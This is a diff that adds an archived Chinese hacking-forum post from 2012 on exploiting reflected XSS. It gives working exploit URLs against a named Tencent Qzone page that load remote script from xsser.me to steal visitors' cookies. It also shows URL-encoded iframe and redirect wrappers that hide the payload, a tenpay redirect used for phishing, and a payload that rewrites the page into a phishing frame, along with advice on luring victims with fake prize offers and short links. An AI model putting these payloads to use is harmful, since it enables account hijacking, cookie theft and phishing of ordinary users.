@@ -1,0 +1,245 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>漫谈反射xss利用</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>漫谈反射xss利用</h1>
+
+<div class="meta">
+
+作者：y35u
+
+<br>
+
+发布时间：2012-12-15 03:01:27
+
+<br>
+
+浏览：5843
+
+&nbsp;&nbsp;
+
+评论：23
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">漫谈反射xss利用</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-15 03:01:27</span>
+<span class="meta_comments"><a href="articles-21198.html#comments">23</a></span>
+                        <span class="meta_author"><a href="members-profile-5035.html" title="y35u" rel="author" class="article-meta-data"><i class="fa fa-user"></i>y35u</a></span>
+                        <span class="meta_eyes">5843</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">晚上无聊，没打草稿，想到哪，写到哪，凑合看吧.<br>
+先打个作者：Y35U<br>
+<br>
+1，反射xss大吗？<br>
+反射xss相比flashxss和存储xss要多多了.<br>
+so对于用户基数越大的网站，反射xss的威力就越大<br>
+因为多嘛，所以利用者会大增。<br>
+再者，存储的封的会快，而反射的封的相对不及时。<br>
+xss中，普遍认为存储的危害最大，那是要看你X谁了<br>
+如果你要x管理员，那肯定是存储的危害大<br>
+如果你要x更多的人（跟你同等身份的访问者），存储的xss可以写蠕虫，效果明显，反射也可以，效果次之。<br>
+如果你要x指定的人（跟你同等身份的访问者），两者效果一样<br>
+<br>
+再读读这个<br>
+<div class="quote"><blockquote>http://www.3hack.com/paper/%E6%B5%85%E8%B0%88%E8%85%BE%E8%AE%AF%E6%9E%B6%E6%9E%84%E7%BC%BA%E9%99%B7.txt</blockquote></div><br>
+
+<br>
+2，怎么找反射xss？<br>
+典型的工具，比如<br>
+<div class="quote"><blockquote>http://www.3hack.com/tools/DOMinatorPro%E7%A0%B4%E8%A7%A3%E7%89%88.txt<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.3hack.com%2Fpaper%2FDOMinator%25E4%25BD%25BF%25E7%2594%25A8%25E5%25AE%259E%25E4%25BE%258B-%25E8%25A7%2586%25E9%25A2%2591.txt" target="_blank">http://www.3hack.com/paper/DOMinator%E4%BD%BF%E7%94%A8%E5%AE%9E%E4%BE%8B-%E8%A7%86%E9%A2%91.txt</a></blockquote></div><br>
+当然还有更多，比如BurpSuite的xsssacn插件，还有一些个人写的专业的工具.<br>
+<br>
+所以反射xss叫只要神器在手，不怕xss没有了。<br>
+某牛说，不用工具，一天找tx的能找几十个.所以说，有技术真可怕。<br>
+<br>
+<br>
+<br>
+<br>
+3，如何把反射xss利用的“天衣无缝”？<br>
+反射跟存储的不同点在什么地方，我们要知道，只要能弥补掉反射的不完美之处，我们才好去处理。<br>
+<br>
+0x1,浏览器的因素，浏览器对反射xss的影响是最大的&nbsp; &nbsp; 解决:bypass各种浏览器，这是可以做到的。<br>
+0x2，反射的url容易被明眼人看出来 解决：使用iframe框架，url跳转<br>
+<br>
+<br>
+<br>
+4.能看看实际案例吗？？<br>
+A.<div id="code0"><pre><code>http://ctc.qzs.qq.com/qzone/v6/newlimit/index.html?s=1&amp;uin=114967639));"&gt;&lt;img src=l onerror=<br>
+xxxxxx</code></pre></div>原型<br>
+<br>
+exp：<div id="code1"><pre><code>http://ctc.qzs.qq.com/qzone/v6/newlimit/index.html?s=1&amp;uin=114967639));"&gt;&lt;img src=l onerror=e=document.createElement('script');e.setAttribute('src','//xsser.me/9NkBwy?1353065417')</code></pre></div>这个已经直接bypass各浏览器了。<br>
+<br>
+<br>
+A-1<br>
+我们直接框架到t00ls.net/index.html页面（举个例子哦）<br>
+在index.html &lt;body&gt;标签内添加<div id="code2"><pre><code>&lt;script&gt;<br>
+var exp='%68%74%74%70%3A%2F%2F%63%74%63%2E%71%7A%73%2E%71%71%2E%63%6F%6D%2F%71%7A%6F%6E%65%2F%76%36%2F%6E%65%77%6C%69%6D%69%74%2F%69%6E%64%65%78%2E%68%74%6D%6C%3F%73%3D%31%26%75%69%6E%3D%31%31%34%39%36%37%36%33%39%29%29%3B%22%3E%3C%69%6D%67%20%73%72%63%3D%6C%20%6F%6E%65%72%72%6F%72%3D%65%3D%64%6F%63%75%6D%65%6E%74%2E%63%72%65%61%74%65%45%6C%65%6D%65%6E%74%28%27%73%63%72%69%70%74%27%29%3B%65%2E%73%65%74%41%74%74%72%69%62%75%74%65%28%27%73%72%63%27%2C%27%2F%2F%78%73%73%65%72%2E%6D%65%2F%39%4E%6B%42%77%79%3F%31%33%35%33%30%36%35%34%31%37%27%29';//上面EXP的完全RUL编码<br>
+urllll = unescape(exp); //解码<br>
+var e=document.createElement('iframe');<br>
+e.width=1;<br>
+e.height=1;<br>
+e.setAttribute('src',urllll);<br>
+document.body.appendChild(e);<br>
+&lt;/script&gt;</code></pre></div>用户体验：t00ls.net，抓到cookies传送到xssserme<br>
+<br>
+A-2<br>
+如果不容许iframe怎么办？即，iframe之后，会跳出该src页面，岂不是暴露了<br>
+那就跳转吧<br>
+EXP：<div id="code3"><pre><code>http://ctc.qzs.qq.com/qzone/v6/newlimit/index.html?s=1&amp;uin=114967639));"&gt;&lt;img src=l onerror=e=document.createElement('script');e.setAttribute('src','//xsser.me/9NkBwy?1353065417');document.body.appendChild(e);&gt;&amp;jump=http%3a%2f%2fuser.qzone.qq.com%2f114967639</code></pre></div>对了一句document.body.appendChild(e);&gt;&amp;jump=http%3a%2f%2fuser.qzone.qq.com%2f114967639<br>
+这个你可以写进xsser.me的js里面，这样url就跟第一个exp一样了。作用就是跳到正常页面去<div id="code4"><pre><code>&lt;script&gt;<br>
+var exp='%68%74%74%70%3A%2F%2F%63%74%63%2E%71%7A%73%2E%71%71%2E%63%6F%6D%2F%71%7A%6F%6E%65%2F%76%36%2F%6E%65%77%6C%69%6D%69%74%2F%69%6E%64%65%78%2E%68%74%6D%6C%3F%73%3D%31%26%75%69%6E%3D%31%31%34%39%36%37%36%33%39%29%29%3B%22%3E%3C%69%6D%67%20%73%72%63%3D%6C%20%6F%6E%65%72%72%6F%72%3D%65%3D%64%6F%63%75%6D%65%6E%74%2E%63%72%65%61%74%65%45%6C%65%6D%65%6E%74%28%27%73%63%72%69%70%74%27%29%3B%65%2E%73%65%74%41%74%74%72%69%62%75%74%65%28%27%73%72%63%27%2C%27%2F%2F%78%73%73%65%72%2E%6D%65%2F%39%4E%6B%42%77%79%3F%31%33%35%33%30%36%35%34%31%37%27%29';<br>
+urllll = unescape(exp); //解码<br>
+window.location.href=urllll;//跳</code></pre></div>用户体验：t00ls.net，跳转到exp地址，再跳到正常页面，因为exp地址跟正常页面地址变化是最后面，跳的也很快，不是技术型的，看不出来，<br>
+<br>
+<br>
+B.<br>
+如果exp不通用，就是要针对ie9，FF有不同的exp<br>
+<br>
+也很简单，ie8，ie9，chrome bypass这样的文章很多，可以看看<br>
+<br>
+那我们要做的就是<br>
+iframe exp.js&nbsp; &nbsp;&nbsp; &nbsp;// exp.js负责判断浏览器版本，然后根据不同版本，输出不同的exp，针对打击<br>
+跟上面的A案例相比，就多一段js代码，即判断浏览器版本<br>
+要多写几个exp，跟A案例一样的形式，针对浏览器主要的有IE8.IE9.火狐.chrome.other（比如360.搜狗,都是用的ie内核）<br>
+<br>
+把exp.js写成通用的，以后你有其他exp的时候，只需替换exp，就不用没次都写代码了，一劳永逸啊。<br>
+<br>
+我写的给朋友看了，人家说非常烂，就不亮了，丢人。<br>
+<br>
+C.<br>
+如果有一个完美的iframe xss，钓鱼的成功率相当之高<div id="code5"><pre><code>http://baoxian.tenpay.com/zhongmin.shtml?redirecturl=http://xj.hk/tenpay/</code></pre></div>可以把<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fxj.hk%2Ftenpay%2F" target="_blank">http://xj.hk/tenpay/</a>用tx微博短地址加密一下。<br>
+<br>
+当然，这个xss也可以去用javascript去抓cookies，但是我觉得钓鱼的危害更大！<br>
+<br>
+当时测试，两用型，如果你害怕对手不上当，可以借鉴案例A去抓cookies ，如果你觉得对手是小白<br>
+这个钓鱼的成功率是相当之高<br>
+<br>
+<br>
+<br>
+D.<br>
+你即要抓cookies，又要钓鱼（太狠了点）<br>
+<br>
+这样就有冲突，因为抓cookies的要点是当前url是其他网站，只是框架了tx的地址<br>
+而钓鱼，则必须url是tx的地址，才可信<br>
+<br>
+所为鱼和胸罩不可得兼、<br>
+<br>
+<br>
+如果都是是纯小白，url又长，倒是可以试试<br>
+做起来很简单，比如案例A来说<br>
+<br>
+在xsserme的js加上<div id="code6"><pre><code>top.document.body.innerHTML="&lt;iframe width=100% height=100% frameborder=0 scrolling=no style=position:absolute;left:0;top:0 src=http://xj.hk/tenpay/&gt;&lt;/iframe&gt;";</code></pre></div>做法跟A-2一样，用调转，比如，标题写着，tx抽奖活动，百分百中奖，大家快去领<br>
+<br>
+把t00ls.net用tx短网址加密，或者直接发微博吧。。。<br>
+<br>
+访问短网址之后，会二级跳到xss地址<br>
+<br>
+这个时候，执行了xssserme的js，先抓了cookies，又重写了页面...............<br>
+<br>
+<br>
+好了，暂时想到这么多，下回再写哈</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/50/35_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5035.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">y35u</span></a><span class="posts">166篇文章</span><span class="posts">1147篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">wechat:13045558888</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
